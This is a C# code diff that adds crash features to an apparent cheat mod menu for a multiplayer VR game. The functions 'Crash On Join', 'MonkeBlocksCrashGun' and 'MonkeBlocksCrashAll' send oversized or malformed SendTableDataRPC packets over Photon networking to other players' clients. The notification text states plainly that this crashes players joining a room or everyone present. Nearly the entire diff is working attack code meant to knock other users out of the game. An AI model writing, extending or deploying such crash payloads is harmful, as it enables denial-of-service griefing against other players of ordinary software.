@@ -8850,5 +8850,147 @@ namespace iiMenu.Mods
             RPCProtection();
             return true;
         }
+
+        private static bool crashOnJoinEnabled;
+        private static void OnPlayerJoinedRoomCrash(NetPlayer player)
+        {
+            if (!crashOnJoinEnabled || !NetworkSystem.Instance.IsMasterClient || player == null) return;
+            if (!NetworkSystem.Instance.InRoom) return;
+            GameEntityManager gameEntityManager = GameEntityManager.GetManagerForZone(GTZone.customMaps);
+            if (gameEntityManager == null || !gameEntityManager.IsZoneActive()) return;
+            if (gameEntityManager.zoneStateData.state != GameEntityManager.ZoneState.WaitingForState) return;
+            int totalBytes = 20000;
+            int packets = (int)Math.Ceiling((double)totalBytes / 512.0);
+            Player photonPlayer = player.GetPlayerRef();
+            if (photonPlayer == null) return;
+            for (int i = 0; i < packets; i++)
+            {
+                int numBytes = Math.Min(512, totalBytes - (i * 512));
+                byte[] packet = new byte[numBytes];
+                for (int j = 0; j < numBytes; j++) packet[j] = (byte)(j % 256);
+                gameEntityManager.photonView.RPC("SendTableDataRPC", photonPlayer, i, totalBytes, packet);
+            }
+        }
+
+        public static void Enable_CrashOnJoin()
+        {
+            if (crashOnJoinEnabled) return;
+            crashOnJoinEnabled = true;
+            RoomSystem.PlayerJoinedEvent += new Action<NetPlayer>(OnPlayerJoinedRoomCrash);
+            NotificationManager.SendNotification("<color=grey>[</color><color=green>CRASH ON JOIN</color><color=grey>]</color> Enabled. Crashes players joining your room.");
+        }
+
+        public static void Disable_CrashOnJoin()
+        {
+            if (!crashOnJoinEnabled) return;
+            crashOnJoinEnabled = false;
+            RoomSystem.PlayerJoinedEvent -= new Action<NetPlayer>(OnPlayerJoinedRoomCrash);
+            NotificationManager.SendNotification("<color=grey>[</color><color=grey>CRASH ON JOIN</color><color=grey>]</color> Disabled.");
+        }
+
+        private static float monkeBlocksCrashGunDelay;
+        public static void MonkeBlocksCrashGun()
+        {
+            if (GetGunInput(false))
+            {
+                var GunData = RenderGun();
+                RaycastHit Ray = GunData.Ray;
+                if (GetGunInput(true) && Time.time > monkeBlocksCrashGunDelay)
+                {
+                    VRRig gunTarget = iiMenu.Utilities.RigUtilities.GetRigFromHit(Ray);
+                    if (gunTarget && !gunTarget.IsLocal())
+                    {
+                        monkeBlocksCrashGunDelay = Time.time + 0.1f;
+                        if (PhotonNetwork.IsMasterClient)
+                        {
+                            BuilderTableNetworking tableNetworking = GetBuilderTableNetworking();
+                            if (tableNetworking != null)
+                            {
+                                BuilderTable table = tableNetworking.GetTable();
+                                if (table != null && table.IsInBuilderZone())
+                                {
+                                    PhotonView pv = tableNetworking.photonView;
+                                    if (pv != null)
+                                    {
+                                        NetPlayer targetPlayer = GetPlayerFromVRRig(gunTarget);
+                                        if (targetPlayer != null && !targetPlayer.IsLocal)
+                                        {
+                                            Player photonPlayer = targetPlayer.GetPlayerRef();
+                                            if (photonPlayer != null)
+                                            {
+                                                byte[] oversizedData = new byte[2000];
+                                                for (int i = 0; i < oversizedData.Length; i++) oversizedData[i] = (byte)(i % 256);
+                                                pv.RPC("SendTableDataRPC", photonPlayer, 1000, oversizedData);
+                                                NotificationManager.SendNotification("<color=grey>[</color><color=green>MONKE BLOCKS CRASH</color><color=grey>]</color> Sent crash payload to target.");
+                                            }
+                                        }
+                                    }
+                                }
+                            }
+                        }
+                        else
+                        {
+                            NotificationManager.SendNotification("<color=grey>[</color><color=red>ERROR</color><color=grey>]</color> You are not master client.");
+                        }
+                    }
+                }
+            }
+        }
+
+        public static void MonkeBlocksCrashAll()
+        {
+            if (!PhotonNetwork.IsMasterClient)
+            {
+                NotificationManager.SendNotification("<color=grey>[</color><color=red>ERROR</color><color=grey>]</color> You are not master client.");
+                return;
+            }
+            BuilderTableNetworking tableNetworking = GetBuilderTableNetworking();
+            if (tableNetworking == null)
+            {
+                NotificationManager.SendNotification("<color=grey>[</color><color=red>ERROR</color><color=grey>]</color> No builder table found.");
+                return;
+            }
+            BuilderTable table = tableNetworking.GetTable();
+            if (table == null || !table.IsInBuilderZone())
+            {
+                NotificationManager.SendNotification("<color=grey>[</color><color=red>ERROR</color><color=grey>]</color> Not in builder zone.");
+                return;
+            }
+            PhotonView pv = tableNetworking.photonView;
+            if (pv == null) return;
+            byte[] oversizedData = new byte[2000];
+            for (int i = 0; i < oversizedData.Length; i++) oversizedData[i] = (byte)(i % 256);
+            foreach (VRRig rig in VRRigCache.ActiveRigs)
+            {
+                if ((bool)rig && !rig.IsLocal())
+                {
+                    NetPlayer player = GetPlayerFromVRRig(rig);
+                    if (player != null && !player.IsLocal)
+                    {
+                        Player photonPlayer = player.GetPlayerRef();
+                        if (photonPlayer != null)
+                        {
+                            pv.RPC("SendTableDataRPC", photonPlayer, 1000, oversizedData);
+                        }
+                    }
+                }
+            }
+            NotificationManager.SendNotification("<color=grey>[</color><color=green>MONKE BLOCKS CRASH</color><color=grey>]</color> Sent crash payloads to all players.");
+        }
+
+        private static BuilderTableNetworking GetBuilderTableNetworking()
+        {
+            BuilderTable[] tables = UnityEngine.Object.FindObjectsByType<BuilderTable>(FindObjectsSortMode.None);
+            if (tables == null || tables.Length == 0) return null;
+            foreach (BuilderTable table in tables)
+            {
+                if (table != null)
+                {
+                    BuilderTableNetworking networking = table.GetComponent<BuilderTableNetworking>();
+                    if (networking != null) return networking;
+                }
+            }
+            return null;
+        }
     }
 }
